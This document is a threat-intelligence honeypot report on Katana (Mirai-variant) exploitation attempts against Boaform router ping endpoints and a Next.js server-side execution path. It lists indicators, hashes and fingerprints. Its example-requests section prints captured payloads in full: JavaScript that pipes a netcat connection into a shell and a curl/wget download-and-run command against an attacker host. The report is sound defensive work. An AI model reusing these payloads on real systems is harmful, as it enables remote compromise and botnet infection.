@@ -1,0 +1,108 @@
+2026-12-30 (Wednesday): Katana Router Exploitation Activity
+
+AUTHORS:
+
+- Will Thomas @BushidoToken
+
+REFERENCES:
+
+- Source: Self-Generated Honeypot Data
+- https://threatfox.abuse.ch/ioc/1880982/
+- https://www.virustotal.com/gui/ip-address/154.90.70.23/community
+
+NOTES:
+
+- The primary activity comprises 11 HTTP requests from one source address between 2026-08-11 08:46:00 UTC and 2026-08-16 02:27:43 UTC
+- Eight requests used the root path; three targeted a Boaform ping-management endpoint.
+- Three distinct JA4H fingerprints were recorded.
+- The request and extracted-content evidence shows multiple command-execution approaches: router ping parameter injection, a JavaScript server-side command execution payload, and retrieval of an architecture-labelled executable.
+- Additional extracted strings contain a separate ARM7 downloader command referencing a different host. The supplied records do not establish that this activity came from the same source as the primary request sequence.
+
+THREAT INTELLIGENCE
+
+- The malware has been tagged in ThreatFox and VirusTotal as Katana, a variant of the Mirai IoT malware family
+
+INFRASTRUCTURE FEATURES:
+
+- The primary source address, 205.237.105[.]132, is associated with three different JA4H fingerprints and multiple payload types.
+- The address 154.90.70[.]23 is repeatedly referenced by payloads that retrieve MIPS and x86-labelled content and provide reverse-shell command channels.
+- A separate command references 196.251.121[.]142 and a path containing an ARM7-labelled executable. This is retained as an independent pivot because a direct source-to-host relationship is not demonstrated.
+- The combination of router-management command injection and a Node.js child-process execution payload may indicate broad opportunistic exploitation across different exposed services (assessed).
+
+DETAILS:
+
+1. Router Management Command Injection:
+
+- Three POST requests target `/boaform/adminformLogout//boaform/admin/formPing6`.
+- The extracted request body contains a command in the `pingAddr` parameter that changes to `/tmp`, downloads `mips` from `hxxp://154.90.70[.]23/mips`, changes its permissions, and executes it with the argument `post`.
+- A later variant first removes an existing `mips` file and then repeats the download and execution sequence.
+- The payload is consistent with command injection through a router ping-management function (assessed from the shell metacharacters and command sequence).
+
+2. JavaScript Server-Side Command Execution:
+
+- Extracted JSON content contains a crafted React Server Components / Next.js-style structure and a JavaScript expression invoking `process.mainModule.require('child_process').execSync(...)`.
+- The command attempts to connect to 154.90.70[.]23 on TCP port 9001 or 10000 and pipe received data into `sh`.
+- Two distinct SHA256 values correspond to the variants using ports 9001 and 10000.
+- This is consistent with an attempted server-side command execution and interactive shell channel (assessed from the embedded JavaScript and netcat pipeline).
+- The evidence does not establish that the target executed the expression or that a connection was established.
+
+3. x86 Payload Retrieval:
+
+- A separate extracted JavaScript payload changes to `/tmp`, removes an existing `x86` file, attempts to retrieve `/x86` using both `curl` and `wget`, saves the result as `pot`, makes it executable, and runs it with the argument `x86`.
+- This appears to be an architecture-specific downloader and execution attempt (assessed from the filename and command arguments).
+
+INFRASTRUCTURE MAP:
+
+   Primary source: 205.237.105[.]132 (France; AS61254)
+      |
+      +--> Boaform ping-management injection
+      |       |
+      |       +--> 154.90.70[.]23/mips
+      |       +--> chmod and execute with argument "post"
+      |
+      +--> JavaScript server-side execution payload
+      |       |
+      |       +--> 154.90.70[.]23:9001
+      |       +--> 154.90.70[.]23:10000
+      |
+      +--> x86 retrieval and execution
+              |
+              +--> 154.90.70[.]23/x86
+
+INDICATORS:
+
+- 1743e8933d1cdaee87792b913324747f340d103a4b3f9ca3b46e125935c14e7f - SHA256 of the 167-byte Boaform ping parameter payload.
+- b05b4d9cfe0feb6ed3f5f2b8405cf2c41293fd887d9d4387c53cc9131c53d34a - SHA256 of the JavaScript command-execution payload using TCP port 10000.
+- 69fdbe61def57feac9f8226255e7d788d0d6365325d91d5b35e3cbe5b1763d20 - SHA256 of the JavaScript command-execution payload using TCP port 9001.
+- 5c14fdab0251069837735583ee9d5393f33d30340ff21e60a82b4c76a90e2a9b - SHA256 of the x86 retrieval and execution payload.
+
+IP ADDRESSES:
+
+- 205.237.105[.]132 - primary observed request source; IPinfo reports France, AS61254 ESTOXY OU.
+- 154.90.70[.]23 - host referenced by the MIPS, x86, and netcat command payloads; IPinfo reports Russia, AS47764 LLC VK.
+
+URIS:
+
+- `/boaform/adminformLogout//boaform/admin/formPing6` - endpoint used by the router ping-management command-injection attempts.
+- `hxxp://154.90.70[.]23/mips` - MIPS-labelled payload retrieval path.
+- `hxxp://154.90.70[.]23/x86` - x86-labelled payload retrieval path.
+
+EXAMPLE REQUESTS:
+- {"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}","_response":{"_prefix":"var res=process.mainModule.require('child_process').execSync('(nc 154.90.70[.]23 10000 | sh) ; echo 11111').toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest: `NEXT_REDIRECT;push;/login?a=${res};307;`});","_chunks":"$Q2","_formData":{"get":"$1:constructor:constructor"}}}
+- {"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}","_response":{"_prefix":"var res=process.mainModule.require('child_process').execSync('(nc 154.90.70[.]23 9001 | sh) ; echo 11111').toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest: `NEXT_REDIRECT;push;/login?a=${res};307;`});","_chunks":"$Q2","_formData":{"get":"$1:constructor:constructor"}}}
+- {"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}","_response":{"_prefix":"var res=process.mainModule.require('child_process').execSync('(cd /tmp; rm -rf x86; curl --output pot hxxp://154.90.70[.]23/x86; wget hxxp://154.90.70[.]23/x86 -O pot; chmod 777 pot; ./pot x86) ; echo 11111').toString().trim();;throw Object.assign(new Error('NEXT_REDIRECT'),{digest: `NEXT_REDIRECT;push;/login?a=${res};307;`});","_chunks":"$Q2","_formData":{"get":"$1:constructor:constructor"}}}
+
+JA4+ FINGERPRINTS:
+
+- JA4H: `po11nn120000_0ccc0c1b17c0_000000000000_000000000000` - 4 requests.
+- JA4H: `he11nn030000_69803879d94f_000000000000_000000000000` - 4 requests.
+- JA4H: `po11nn040000_f02aeb9f0c5c_000000000000_000000000000` - 3 requests.
+
+ASSESSMENT:
+
+- The evidence shows several distinct attempts to obtain command execution and deploy follow-on payloads, including router command injection and a JavaScript server-side execution technique.
+- The JavaScript payload is particularly notable because it invokes Node.js child-process functionality and attempts to pipe a remote TCP session into a shell. Its structure is consistent with exploitation of a React Server Components / Next.js-style processing path (assessed); no CVE or specific product version is assigned from this evidence alone.
+
+LIMITATIONS:
+
+- The payload files themselves were not available; analysis is limited to captured command strings and their hashes.
